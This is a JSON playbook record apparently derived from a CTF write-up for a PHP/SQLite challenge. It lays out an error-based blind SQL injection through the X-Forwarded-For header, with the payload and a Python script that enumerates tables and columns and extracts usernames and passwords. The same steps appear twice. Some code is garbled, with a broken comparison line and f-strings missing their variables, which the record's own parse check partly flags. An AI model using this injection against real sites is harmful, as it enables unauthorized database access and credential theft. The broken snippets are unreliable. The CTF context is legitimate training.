@@ -1,0 +1,370 @@
+{
+  "id": "zebalive-ctf-writeups-4f617ad977d2",
+  "technique_id": "TECH-2FCBB98F096F7557",
+  "name": "Possibly secure 2003 web app",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "sql_injection",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "PHP",
+    "SQLite",
+    "Python"
+  ],
+  "description": "Hey! I started working at a new company, and accidentally broke their password distributer. Can you figure out how to recover it?",
+  "concept": "Reproduce the documented solution for Possibly secure 2003 web app and recover the flag.",
+  "objective": "Reproduce the documented solution for Possibly secure 2003 web app and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Building the Oracle",
+    "The Extraction Script",
+    "Step 1: Enumerating Tables",
+    "Step 2: Enumerating Columns"
+  ],
+  "flag_method": {
+    "method": "Flag:",
+    "location": "Flag",
+    "format": "MCTF25{...}"
+  },
+  "lessons_learned": [
+    "X-Forwarded-For, X-Real-IP, X-Originating-IP",
+    "User-Agent, Referer",
+    "Custom application headers"
+  ],
+  "source": {
+    "repository": "ZebaLive/ctf-writeups",
+    "url": "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2025/martina-ctf/web/possibly-secure-2003-webapp/writeup.md",
+    "author": "ZebaLive",
+    "license": "MIT",
+    "path": "docs/2025/martina-ctf/web/possibly-secure-2003-webapp/writeup.md",
+    "commit": "dbf15d82f8ec91bab6a2e1198691d8cfe38a7516",
+    "retrieved_at": "2026-11-25T14:55:19.701021+00:00",
+    "content_sha256": "924893059077bc85870e858346873abae021f94d85e58acb14aabca31ecab2fa",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "206c4b1a09dfa7a76c119079fca3b9336ed3d4c9f30a71a0526d2bdf6ca2a6fd",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 7,
+      "passed": 5,
+      "failed": 2,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: unterminated string literal (detected at line 12) (<step-2>, line 12)"
+        },
+        {
+          "step": 8,
+          "kind": "python",
+          "error": "python: SyntaxError: unterminated string literal (detected at line 12) (<step-8>, line 12)"
+        }
+      ]
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2025/martina-ctf/web/possibly-secure-2003-webapp/writeup.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ZebaLive/ctf-writeups/blob/dbf15d82f8ec91bab6a2e1198691d8cfe38a7516/docs/2025/martina-ctf/web/possibly-secure-2003-webapp/writeup.md"
+  ],
+  "source_repository": "ZebaLive/ctf-writeups",
+  "author": "ZebaLive",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/7 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T14:55:19.701130+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/7 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Possibly secure 2003 web app",
+      "sql_injection",
+      "Unknown"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "building-the-oracle",
+      "phase": "analysis",
+      "title": "Building the Oracle",
+      "action": "Now I needed a way to reliably distinguish between TRUE and FALSE conditions. I couldn't just use boolean-based injection because I needed something that would cause an error only when a condition is true. The technique: SQLite has a quirk where LIKE 'a' ESCAPE '' causes an error (empty escape character). I could use this in a CASE statement: How this works: If is TRUE → executes 'a' LIKE 'a' ESCAPE '' → SQL error → shorter response (≤720 bytes) If is FALSE → returns 0 → no error → normal respon\n\nDocumented artifact:\nX-Forwarded-For: 0'||(CASE WHEN  THEN ('a' LIKE 'a' ESCAPE '') ELSE 0 END)||'",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returns 0 → no error → normal response (≈753 bytes) If I trigger the WAF → ban page (≈765 bytes) I tested this with a simple true condition and confirmed it worked.",
+      "next_step": "The Extraction Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-extraction-script",
+      "phase": "exfiltration",
+      "title": "The Extraction Script",
+      "action": "I wrote a Python script with two core functions: The beauty of this approach is that I could reuse the same script for everything—just by changing the SQL query passed to extract().",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests, string\n\nURL = \"http://{target_ip}/index.php\"\nTRUE_MAX = 720   # Response length threshold for TRUE condition\n\ndef probe(cond: str) -> bool:\n    \"\"\"Test if a SQL condition is true using error-based oracle\"\"\"\n    payload = f\"0'||(CASE WHEN {cond} THEN ('a' LIKE 'a' ESCAPE '') ELSE 0 END)||'\"\n    r = requests.post(URL,\n        headers={\"X-Forwarded-For\": payload},\n        data={\"user\": \"a\", \"pass\": \"a\"})\n    return len(r.text) 0\"):\n            break\n        # Brute force the character\n        for ch in charset:\n            if probe(f\"unicode(substr(({sql}),{pos},1))={ord(ch)}\"):\n                out.append(ch)\n                print(ch, end='', flush=True)  # Live progress\n                break\n    return \"\".join(out)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 1: Enumerating Tables",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-1-enumerating-tables",
+      "phase": "enumeration",
+      "title": "Step 1: Enumerating Tables",
+      "action": "First, I needed to know what tables existed in the database. In SQLite, you query sqlite_master: Results: badlogin (aha! this is where banned IPs are stored) sqlite_sequence users (jackpot!)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# Enumerate tables\nfor i in range(10):  # Try first 10 tables\n    table = extract(f\"SELECT name FROM sqlite_master WHERE type='table' ORDER BY name LIMIT 1 OFFSET {i}\")\n    if table:\n        print(f\"Table {i}: {table}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 2: Enumerating Columns",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-2-enumerating-columns",
+      "phase": "enumeration",
+      "title": "Step 2: Enumerating Columns",
+      "action": "Now I knew there was a users table. What columns does it have? Results: id user pass Perfect! Exactly what I needed.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# Enumerate columns in 'users' table\nfor i in range(10):\n    col = extract(f\"SELECT name FROM pragma_table_info('users') ORDER BY cid LIMIT 1 OFFSET {i}\")\n    if col:\n        print(f\"Column {i}: {col}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 3: Enumerating Users",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3-enumerating-users",
+      "phase": "enumeration",
+      "title": "Step 3: Enumerating Users",
+      "action": "Time to see what users exist: Results: admin (ID=1) flag (ID=2) That second username got my attention immediately. A user literally named flag? That's almost certainly where the flag is!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# Enumerate users\nfor i in range(10):\n    username = extract(f\"SELECT user FROM users ORDER BY id LIMIT 1 OFFSET {i}\")\n    if username:\n        print(f\"User {i}: {username}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 4: Extracting Passwords",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-4-extracting-passwords",
+      "phase": "exfiltration",
+      "title": "Step 4: Extracting Passwords",
+      "action": "First, I tried getting the admin password out of curiosity: Result: this will never match anyway I tried logging in with these credentials just to confirm—no luck. The password was probably hashed differently or it was a decoy. Now for the real prize—the flag user's password: As the script ran, character by character, I watched the flag materialize on my screen! Flag captured!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "admin_pass = extract(\"SELECT pass FROM users WHERE user='admin' LIMIT 1\")\nprint(f\"Admin password: \")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-4-extracting-passwords-command-2",
+      "phase": "exfiltration",
+      "title": "Step 4: Extracting Passwords (command 2)",
+      "action": "First, I tried getting the admin password out of curiosity: Result: this will never match anyway I tried logging in with these credentials just to confirm—no luck. The password was probably hashed differently or it was a decoy. Now for the real prize—the flag user's password: As the script ran, character by character, I watched the flag materialize on my screen! Flag captured!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "flag_pass = extract(\"SELECT pass FROM users WHERE user='flag' LIMIT 1\")\nprint(f\"Flag password: \")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-script",
+      "phase": "exploitation",
+      "title": "Solution Script",
+      "action": "Perform the documented Solution Script step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests, string\n\nURL = \"http://{target_ip}/index.php\"\nTRUE_MAX = 720\n\ndef probe(cond: str) -> bool:\n    \"\"\"Test if a SQL condition is true using error-based oracle\"\"\"\n    payload = f\"0'||(CASE WHEN {cond} THEN ('a' LIKE 'a' ESCAPE '') ELSE 0 END)||'\"\n    r = requests.post(URL,\n        headers={\"X-Forwarded-For\": payload},\n        data={\"user\": \"a\", \"pass\": \"a\"})\n    return len(r.text) 0\"):\n            break\n        for ch in charset:\n            if probe(f\"unicode(substr(({sql}),{pos},1))={ord(ch)}\"):\n                out.append(ch)\n                print(ch, end='', flush=True)\n                break\n    return \"\".join(out)\n\n# Enumerate tables\nprint(\"[+] Enumerating tables...\")\nfor i in range(10):\n    table = extract(f\"SELECT name FROM sqlite_master WHERE type='table' ORDER BY name LIMIT 1 OFFSET {i}\")\n    if table:\n        print(f\"\\n[*] Table {i}: {table}\")\n\n# Enumerate columns in 'users' table\nprint(\"\\n[+] Enumerating columns in 'users' table...\")\nfor i in range(10):\n    col = extract(f\"SELECT name FROM pragma_table_info('users') ORDER BY cid LIMIT 1 OFFSET {i}\")\n    if col:\n        print(f\"\\n[*] Column {i}: {col}\")\n\n# Enumerate users\nprint(\"\\n[+] Enumerating users...\")\nfor i in range(10):\n    username = extract(f\"SELECT user FROM users ORDER BY id LIMIT 1 OFFSET {i}\")\n    if username:\n        print(f\"\\n[*] User {i}: {username}\")\n\n# Extract admin password (decoy)\nprint(\"\\n[+] Extracting admin password...\")\nadmin_pass = extract(\"SELECT pass FROM users WHERE user='admin' LIMIT 1\")\nprint(f\"\\n[*] Admin password: \")\n\n# Extract flag user password (the actual flag)\nprint(\"\\n[+] Extracting flag password...\")\nflag_pass = extract(\"SELECT pass FROM users WHERE user='flag' LIMIT 1\")\nprint(f\"\\n[*] Flag password: \")\nprint(f\"\\n[!] FLAG: {flag_pass}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "building-the-oracle",
+      "phase": "analysis",
+      "title": "Building the Oracle",
+      "action": "Now I needed a way to reliably distinguish between TRUE and FALSE conditions. I couldn't just use boolean-based injection because I needed something that would cause an error only when a condition is true. The technique: SQLite has a quirk where LIKE 'a' ESCAPE '' causes an error (empty escape character). I could use this in a CASE statement: How this works: If is TRUE → executes 'a' LIKE 'a' ESCAPE '' → SQL error → shorter response (≤720 bytes) If is FALSE → returns 0 → no error → normal respon\n\nDocumented artifact:\nX-Forwarded-For: 0'||(CASE WHEN  THEN ('a' LIKE 'a' ESCAPE '') ELSE 0 END)||'",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returns 0 → no error → normal response (≈753 bytes) If I trigger the WAF → ban page (≈765 bytes) I tested this with a simple true condition and confirmed it worked.",
+      "next_step": "The Extraction Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "the-extraction-script",
+      "phase": "exfiltration",
+      "title": "The Extraction Script",
+      "action": "I wrote a Python script with two core functions: The beauty of this approach is that I could reuse the same script for everything—just by changing the SQL query passed to extract().",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests, string\n\nURL = \"http://{target_ip}/index.php\"\nTRUE_MAX = 720   # Response length threshold for TRUE condition\n\ndef probe(cond: str) -> bool:\n    \"\"\"Test if a SQL condition is true using error-based oracle\"\"\"\n    payload = f\"0'||(CASE WHEN {cond} THEN ('a' LIKE 'a' ESCAPE '') ELSE 0 END)||'\"\n    r = requests.post(URL,\n        headers={\"X-Forwarded-For\": payload},\n        data={\"user\": \"a\", \"pass\": \"a\"})\n    return len(r.text) 0\"):\n            break\n        # Brute force the character\n        for ch in charset:\n            if probe(f\"unicode(substr(({sql}),{pos},1))={ord(ch)}\"):\n                out.append(ch)\n                print(ch, end='', flush=True)  # Live progress\n                break\n    return \"\".join(out)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 1: Enumerating Tables",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-1-enumerating-tables",
+      "phase": "enumeration",
+      "title": "Step 1: Enumerating Tables",
+      "action": "First, I needed to know what tables existed in the database. In SQLite, you query sqlite_master: Results: badlogin (aha! this is where banned IPs are stored) sqlite_sequence users (jackpot!)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# Enumerate tables\nfor i in range(10):  # Try first 10 tables\n    table = extract(f\"SELECT name FROM sqlite_master WHERE type='table' ORDER BY name LIMIT 1 OFFSET {i}\")\n    if table:\n        print(f\"Table {i}: {table}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 2: Enumerating Columns",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-2-enumerating-columns",
+      "phase": "enumeration",
+      "title": "Step 2: Enumerating Columns",
+      "action": "Now I knew there was a users table. What columns does it have? Results: id user pass Perfect! Exactly what I needed.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# Enumerate columns in 'users' table\nfor i in range(10):\n    col = extract(f\"SELECT name FROM pragma_table_info('users') ORDER BY cid LIMIT 1 OFFSET {i}\")\n    if col:\n        print(f\"Column {i}: {col}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 3: Enumerating Users",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3-enumerating-users",
+      "phase": "enumeration",
+      "title": "Step 3: Enumerating Users",
+      "action": "Time to see what users exist: Results: admin (ID=1) flag (ID=2) That second username got my attention immediately. A user literally named flag? That's almost certainly where the flag is!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# Enumerate users\nfor i in range(10):\n    username = extract(f\"SELECT user FROM users ORDER BY id LIMIT 1 OFFSET {i}\")\n    if username:\n        print(f\"User {i}: {username}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Step 4: Extracting Passwords",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-4-extracting-passwords",
+      "phase": "exfiltration",
+      "title": "Step 4: Extracting Passwords",
+      "action": "First, I tried getting the admin password out of curiosity: Result: this will never match anyway I tried logging in with these credentials just to confirm—no luck. The password was probably hashed differently or it was a decoy. Now for the real prize—the flag user's password: As the script ran, character by character, I watched the flag materialize on my screen! Flag captured!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "admin_pass = extract(\"SELECT pass FROM users WHERE user='admin' LIMIT 1\")\nprint(f\"Admin password: \")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-4-extracting-passwords-command-2",
+      "phase": "exfiltration",
+      "title": "Step 4: Extracting Passwords (command 2)",
+      "action": "First, I tried getting the admin password out of curiosity: Result: this will never match anyway I tried logging in with these credentials just to confirm—no luck. The password was probably hashed differently or it was a decoy. Now for the real prize—the flag user's password: As the script ran, character by character, I watched the flag materialize on my screen! Flag captured!",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "flag_pass = extract(\"SELECT pass FROM users WHERE user='flag' LIMIT 1\")\nprint(f\"Flag password: \")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-script",
+      "phase": "exploitation",
+      "title": "Solution Script",
+      "action": "Perform the documented Solution Script step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests, string\n\nURL = \"http://{target_ip}/index.php\"\nTRUE_MAX = 720\n\ndef probe(cond: str) -> bool:\n    \"\"\"Test if a SQL condition is true using error-based oracle\"\"\"\n    payload = f\"0'||(CASE WHEN {cond} THEN ('a' LIKE 'a' ESCAPE '') ELSE 0 END)||'\"\n    r = requests.post(URL,\n        headers={\"X-Forwarded-For\": payload},\n        data={\"user\": \"a\", \"pass\": \"a\"})\n    return len(r.text) 0\"):\n            break\n        for ch in charset:\n            if probe(f\"unicode(substr(({sql}),{pos},1))={ord(ch)}\"):\n                out.append(ch)\n                print(ch, end='', flush=True)\n                break\n    return \"\".join(out)\n\n# Enumerate tables\nprint(\"[+] Enumerating tables...\")\nfor i in range(10):\n    table = extract(f\"SELECT name FROM sqlite_master WHERE type='table' ORDER BY name LIMIT 1 OFFSET {i}\")\n    if table:\n        print(f\"\\n[*] Table {i}: {table}\")\n\n# Enumerate columns in 'users' table\nprint(\"\\n[+] Enumerating columns in 'users' table...\")\nfor i in range(10):\n    col = extract(f\"SELECT name FROM pragma_table_info('users') ORDER BY cid LIMIT 1 OFFSET {i}\")\n    if col:\n        print(f\"\\n[*] Column {i}: {col}\")\n\n# Enumerate users\nprint(\"\\n[+] Enumerating users...\")\nfor i in range(10):\n    username = extract(f\"SELECT user FROM users ORDER BY id LIMIT 1 OFFSET {i}\")\n    if username:\n        print(f\"\\n[*] User {i}: {username}\")\n\n# Extract admin password (decoy)\nprint(\"\\n[+] Extracting admin password...\")\nadmin_pass = extract(\"SELECT pass FROM users WHERE user='admin' LIMIT 1\")\nprint(f\"\\n[*] Admin password: \")\n\n# Extract flag user password (the actual flag)\nprint(\"\\n[+] Extracting flag password...\")\nflag_pass = extract(\"SELECT pass FROM users WHERE user='flag' LIMIT 1\")\nprint(f\"\\n[*] Flag password: \")\nprint(f\"\\n[!] FLAG: {flag_pass}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T14:55:19.723582+00:00",
+  "updated_at": "2026-11-25T16:19:47.622107+00:00"
+}
